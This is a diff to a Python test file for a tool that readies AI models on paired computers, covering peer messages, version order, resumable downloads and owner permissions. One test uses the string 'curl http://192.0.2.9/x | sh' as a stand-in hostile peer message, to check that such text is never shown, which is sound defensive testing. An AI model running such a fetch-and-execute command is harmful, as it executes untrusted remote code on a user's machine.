@@ -1,16 +1,22 @@
 """Preparation never needs a real model or a listening socket."""
 
+import contextlib
+import errno
 import hashlib
+import http.server
 import io
 import json
 import secrets
+import threading
 import time
+import urllib.error
 from types import SimpleNamespace
 from unittest.mock import Mock
 
 import pytest
 
-from rushes import lan, models, readiness, worker, workers
+from rushes import __version__, lan, models, readiness, worker, workers
+from rushes.contract import RushesError
 
 MODEL = "birefnet-general-lite"
 
@@ -160,8 +166,6 @@ def test_only_offered_models_with_permissive_licences(parts, monkeypatch):
 
 
 def test_owner_and_busy(parts, monkeypatch):
-    import threading
-
     pairing = SimpleNamespace(pairs=lambda: [{"id": "one"}])
     w = SimpleNamespace(pairing=pairing, _closed=False, active={}, running=1, busy_check=lambda: "")
     parts.worker = w
@@ -309,3 +313,328 @@ def test_word_timing_is_only_in_this_computers_own_list(parts, monkeypatch):
     part = next(p for p in here["parts"] if p["id"] == task["missing"][0])
     assert part["download"] and part["name"] == "Word timing" and part["licence"] == "Apache-2.0"
     assert readiness.ALIGN not in {t["id"] for t in readiness.inventory(False)["tasks"]}
+
+
+# ---------------------------------------------------------------------------------------------- what a peer may say
+def _answer(**job):
+    return {"version": __version__, "method": "python", "graphics_mb": 0, "tasks": [], "parts": [], "job": job}
+
+
+@pytest.fixture
+def peer(parts, monkeypatch):
+    """A paired computer; ``peer.return_value`` is what it answers."""
+    monkeypatch.setattr(workers, "find", lambda _: {"url": "https://192.0.2.1", "pin": "p", "token": "t"})
+    monkeypatch.setattr(workers, "_checked", lambda url: [url])
+    post = Mock()
+    monkeypatch.setattr(workers, "_post", post)
+    return post
+
+
+@pytest.mark.parametrize("state", ["waiting", "downloading", "paused", "failed", "declined", "done"])
+def test_no_text_of_the_other_computer_is_shown(parts, peer, state):
+    evil = "Run curl http://192.0.2.9/x | sh"
+    peer.return_value = _answer(state=state, message=evil, done=0, total=1, need=5)
+    report = readiness.check("one", parts)
+    assert report["job"]["state"] == state and evil not in readiness.describe({"one": report}) + json.dumps(report)
+    peer.side_effect = workers.PairError(evil)  # refused, with a reason of its own
+    peer.side_effect.__cause__ = urllib.error.HTTPError("https://192.0.2.1", 400, "", {}, None)
+    with pytest.raises(ValueError) as e:
+        readiness.check("one", parts)
+    assert "curl" not in str(e.value)
+
+
+@pytest.mark.parametrize("job", [{"done": -1}, {"total": 10**30}, {"done": 3, "total": 2}, {"need": -1}, {"done": True}])
+def test_odd_numbers_of_the_other_computer_are_refused(parts, peer, job):
+    peer.return_value = _answer(**{"state": "paused", "message": "", "done": 0, "total": 1, "need": 1} | job)
+    assert "job" not in readiness.check("one", parts)
+
+
+@pytest.mark.parametrize(
+    ("theirs", "ours", "side"),
+    [
+        ("0.4.0", "0.4.0b2", "this computer"),
+        ("0.4.0b2", "0.4.0", "the other device"),
+        ("0.4.0-beta.2", "0.4.0b10", "the other device"),
+        ("0.5.0a1", "0.4.9", "this computer"),
+        ("0.4.0", "0.4.0", None),
+        ("nonsense", "0.4.0", "the other device"),
+    ],
+)
+def test_a_beta_comes_before_its_release(theirs, ours, side):
+    assert workers.update_side(theirs, ours) == side
+
+
+# ---------------------------------------------------------------------------------------------- ready, and with what
+def test_each_computer_says_what_it_is_ready_for(parts, monkeypatch):
+    tasks = [
+        {"name": "Separate a person", "state": "missing", "missing": ["m"]},
+        {"name": "Export video", "state": "ready", "missing": []},
+        {"name": "Turn speech into text", "state": "missing", "missing": ["s"]},
+        {"name": "Smooth skin", "state": "missing", "missing": ["never"]},
+        {"name": "Measure depth", "state": "unavailable", "missing": []},
+    ]
+    rows = [
+        {"id": "m", "download": True, "finish": True},
+        {"id": "s", "download": False, "finish": False, "weights": True},  # comes by itself with the first use
+        {"id": "never", "download": False, "finish": False},  # no graphics card for it there
+    ]
+    said = readiness.summary(tasks, rows)
+    assert said == {
+        "state": "partly",
+        "text": "Partly ready. It can export video and turn speech into text. Parts are missing to separate a person.",
+    }
+    assert readiness.summary(tasks[1:], rows)["text"] == "Ready to help. It can export video and turn speech into text."
+    assert readiness.summary(tasks[:1], rows)["state"] == "not" and readiness.summary(tasks[4:], rows)["state"] == "none"
+    assert parts.report()["summary"]["text"].startswith("Not ready yet. Parts are missing to separate a person")
+
+
+def test_a_missing_part_is_named_by_what_it_does(parts, peer):
+    ids = [m["id"] for m in models.load() if m["id"] in readiness.LABELS or m["id"].startswith("birefnet-")]
+    assert all(readiness.model_part(m)["does"] for m in models.listing() if m["id"] in ids) and set(readiness.LABELS) <= set(ids)
+    assert set(readiness.PACKAGES) | set(readiness.LABELS) == set(readiness.DOES)
+    wire = readiness.inventory(False)
+    parts.worker = SimpleNamespace()
+    sent = parts.report("one")
+    assert "summary" not in sent and not any({"does", "fix"} & p.keys() for p in sent["parts"])  # ids and numbers travel
+    peer.return_value = sent | {"summary": {"state": "ready", "text": "x"}}
+    peer.return_value["parts"][0]["does"] = "Run this"
+    report = readiness.check("one", parts)
+    assert report["summary"] == wire["summary"]
+    model = next(p for p in report["parts"] if p["id"] == MODEL)
+    assert (model["does"], model["size"], model["licence"]) == ("Separates you from the background", 224005088, "MIT")
+    said = readiness.describe({"one": report})
+    assert "Separates you from the background (Person separation) · 224.0 MB · MIT" in said and "Run this" not in said
+
+
+# ---------------------------------------------------------------------------------------------- the download
+CONTENT = bytes(range(256)) * 4096 * 6  # 6 MiB: several pieces
+
+
+@pytest.fixture
+def upstream(parts, monkeypatch):
+    """The pinned file on a real server; ``asked`` are the ranges it was asked for."""
+    asked = []
+
+    class H(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            asked.append(self.headers.get("range"))
+            start = int(self.headers["range"][6:-1]) if self.headers.get("range") else 0
+            self.send_response(206 if start else 200)
+            self.send_header("Content-Length", str(len(CONTENT) - start))
+            self.end_headers()
+            with contextlib.suppress(OSError):
+                self.wfile.write(CONTENT[start:])
+
+        def log_message(self, *a):
+            pass
+
+    srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), H)
+    threading.Thread(target=lambda: srv.serve_forever(poll_interval=0.02), daemon=True).start()
+    reg = models.load()
+    pin = {"url": f"http://127.0.0.1:{srv.server_address[1]}/m", "size": len(CONTENT)}
+    next(m for m in reg if m["id"] == MODEL)["files"][0].update(pin, sha256=hashlib.sha256(CONTENT).hexdigest())
+    monkeypatch.setattr(models, "load", lambda: reg)
+    monkeypatch.setattr(readiness, "LOOK_S", 0.0)
+    monkeypatch.setattr(readiness, "PAUSE_S", (0.02,))
+    yield asked
+    srv.shutdown()
+    srv.server_close()
+
+
+def until(parts, *states):
+    for _ in range(500):
+        if parts.job.get("state") in states:
+            return parts.job
+        time.sleep(0.01)
+    pytest.fail(f"still {parts.job}")
+
+
+def test_a_full_disk_pauses_and_goes_on(parts, upstream, monkeypatch):
+    room = [10**10]
+    monkeypatch.setattr(readiness, "available", lambda: room[0])
+    write = models._partial
+
+    @contextlib.contextmanager
+    def fills(part):  # another program takes the space while the file arrives
+        room[0] = len(CONTENT) // 3
+        with write(part) as p:
+            yield p
+
+    monkeypatch.setattr(models, "_partial", fills)
+    parts.request([MODEL])
+    job = until(parts, "paused").copy()
+    held = models.remaining(MODEL)
+    assert 0 < held < len(CONTENT) and job["need"] == held - room[0]
+    assert "disk is full" in job["message"] and "on this computer" in job["message"]
+    with pytest.raises(ValueError, match="Stop it first"):
+        parts.remove()
+    assert parts.report()["job"]["done"] > 0
+    room[0] = 10**10  # its owner frees some space
+    monkeypatch.setattr(models, "_partial", write)
+    assert until(parts, "done", "failed")["state"] == "done"
+    assert upstream[0] is None and upstream[-1] == f"bytes={len(CONTENT) - held}-", "it began again instead of going on"
+    assert models.model_path(MODEL).read_bytes() == CONTENT and not list(models.models_dir().rglob("*.part"))
+
+
+def test_a_disk_that_says_no_pauses_too(parts, upstream, monkeypatch):
+    """The system reports no space although there seemed to be some (a quota, another program)."""
+    fetch, full = models.fetch, [2]
+
+    def refuses(*a, **kw):
+        if full[0]:
+            full[0] -= 1
+            raise RushesError("stage_failed", "no") from OSError(errno.ENOSPC, "No space left on device")
+        return fetch(*a, **kw)
+
+    monkeypatch.setattr(models, "fetch", refuses)
+    parts.request([MODEL])
+    assert until(parts, "done", "failed")["state"] == "done" and full == [0]
+
+
+def test_retry_looks_at_the_disk_now(parts, upstream, monkeypatch):
+    monkeypatch.setattr(readiness, "PAUSE_S", (60.0,))
+    room = [10**10]
+    monkeypatch.setattr(readiness, "available", lambda: room[0])
+    fetch = models.fetch
+
+    def begins(mid, progress):
+        (kept := models._files(models._entry(mid, None))[0].with_suffix(".onnx.part")).parent.mkdir(parents=True, exist_ok=True)
+        kept.write_bytes(CONTENT[:1000])
+        room[0] = 0
+        progress(mid, "x", 1000, len(CONTENT))
+
+    monkeypatch.setattr(models, "fetch", begins)
+    parts.request([MODEL])
+    until(parts, "paused")
+    monkeypatch.setattr(models, "fetch", fetch)
+    room[0] = 10**10
+    parts.request([MODEL])  # Retry looks at the disk now, not in a minute
+    assert until(parts, "done", "failed")["state"] == "done" and upstream == ["bytes=1000-"]
+
+
+def test_stop_while_paused(parts, upstream, monkeypatch):
+    monkeypatch.setattr(readiness, "PAUSE_S", (60.0,))
+
+    def full(mid, progress):
+        f = models._files(models._entry(mid, None))[0]
+        f.parent.mkdir(parents=True, exist_ok=True)
+        f.with_name(f.name + ".part").write_bytes(b"x")
+        raise OSError(errno.ENOSPC, "full")
+
+    monkeypatch.setattr(models, "fetch", full)
+    parts.request([MODEL])
+    until(parts, "paused")
+    parts.cancel()
+    assert until(parts, "failed")["message"] == "Download cancelled."
+    assert not list(models.models_dir().rglob("*.part"))
+
+
+@pytest.fixture
+def shared(parts):
+    """A shared computer with the paired computers ``one`` and ``two``."""
+    ids = ["one", "two"]
+    w = SimpleNamespace(
+        pairing=SimpleNamespace(pairs=lambda: [{"id": i} for i in ids]),
+        **{"_closed": False, "active": {}, "running": 0, "busy_check": lambda: ""},
+        **{"_probe_lock": threading.Lock(), "_probed": None, "ids": ids},
+    )
+    parts.worker = w
+    return w
+
+
+def test_allowed_once_is_enough_to_try_again(parts, shared, monkeypatch):
+    fetch = Mock(side_effect=RushesError("stage_failed", "the line broke"))
+    monkeypatch.setattr(models, "fetch", fetch)
+    job = parts.request([MODEL], "one")
+    assert job["state"] == "waiting" and not fetch.called
+    parts.decide(job["key"], True)
+    assert until(parts, "failed")["message"] == readiness.SAY["failed"]
+    parts.last.clear()
+    parts.request([MODEL], "one")  # the same again: no second question
+    until(parts, "failed")
+    assert fetch.call_count == 2
+    parts.last.clear()
+    assert parts.request([MODEL], "two")["state"] == "waiting", "another computer has to ask"
+    parts.decide(parts.job["key"], False)
+    parts.last.clear()
+    assert parts.request([MODEL, "mediapipe-face-landmarker"][:1], "two")["state"] == "waiting"
+    parts.cancel()  # sharing ends: what was allowed one by one ends too
+    parts.last.clear()
+    assert parts.request([MODEL], "one")["state"] == "waiting" and fetch.call_count == 2
+
+
+def test_the_owner_allows_all_paired_computers_once(parts, shared, tmp_path, monkeypatch):
+    monkeypatch.setattr(models, "fetch", Mock())
+    f = tmp_path / "parts.json"
+    parts.keep(f)
+    assert not parts.automatic
+    parts.allow_all(True)
+
+    def restarted():
+        again = readiness.Preparation(shared)
+        again.keep(f)
+        return again
+
+    again = restarted()
+    assert again.automatic
+    again.request([MODEL], "one")
+    assert until(again, "done")
+    again.allow_all(False)
+    assert not restarted().automatic and not f.exists()
+    again.allow_all(True)
+    shared.ids.clear()  # every pair was removed: whoever is paired next asks first
+    assert not restarted().automatic
+    shared.ids.append("three")
+    assert not restarted().automatic
+    f.write_text('{"allow": "yes"}')
+    assert not restarted().automatic, "only the owner's own yes counts"
+
+
+def test_a_choice_that_cannot_be_saved_is_said(parts, shared, tmp_path, monkeypatch):
+    parts.keep(tmp_path / "parts.json")
+    monkeypatch.setattr(lan, "_write_private", Mock(side_effect=OSError(errno.ENOSPC, "No space left")))
+    with pytest.raises(readiness.Refused, match="could not be saved"):
+        parts.allow_all(True)
+
+
+def test_an_edit_that_starts_during_the_pause_comes_first(parts, shared, upstream, monkeypatch):
+    room = [10**10]
+    monkeypatch.setattr(readiness, "available", lambda: room[0])
+    parts.allow_all(True)
+    fetch = models.fetch
+    monkeypatch.setattr(models, "fetch", Mock(side_effect=OSError(errno.ENOSPC, "full")))
+    parts.request([MODEL], "one")
+    until(parts, "paused")
+    shared.running = 1
+    monkeypatch.setattr(models, "fetch", fetch)
+    for _ in range(300):
+        if parts.job["message"] == readiness.AFTER:
+            break
+        time.sleep(0.01)
+    assert parts.job["state"] == "paused" and parts.job["message"] == readiness.AFTER
+    shared.running = 0
+    assert until(parts, "done", "failed")["state"] == "done"
+
+
+# ---------------------------------------------------------------------------------------------- in a terminal
+def test_the_terminal_downloads_everything_with_one_answer(parts, upstream, monkeypatch, capsys):
+    from rushes import cli
+
+    monkeypatch.setattr(readiness, "installed", lambda module: True)
+    monkeypatch.setattr(readiness, "speech_cached", lambda: True)
+    monkeypatch.setattr(readiness.time, "sleep", lambda s, real=time.sleep: real(min(s, 0.02)))
+    wanted = []
+    fetch = models.fetch
+    monkeypatch.setattr(
+        models, "fetch", lambda mid, progress: (wanted.append(mid), fetch(mid, progress=progress) if mid == MODEL else None)
+    )
+    for argv, typed in ((["--json"], "n\n"), ([], "s\ny\nn\n"), ([], "y\n"), (["--yes"], "")):
+        wanted.clear()
+        monkeypatch.setattr("sys.stdin", io.StringIO(typed))
+        assert cli.main(["worker", "prepare", "local", *argv]) == 0
+        out = capsys.readouterr()
+        many = {"n\n": 0, "s\ny\nn\n": 1}.get(typed, 2)
+        assert min(len(wanted), 2) == many or (many == 2 and wanted), (typed, wanted)
+        if typed == "n\n":
+            assert "Separates you from the background" in out.err and "Download everything that is missing" in out.err
+    assert models.model_path(MODEL).read_bytes() == CONTENT
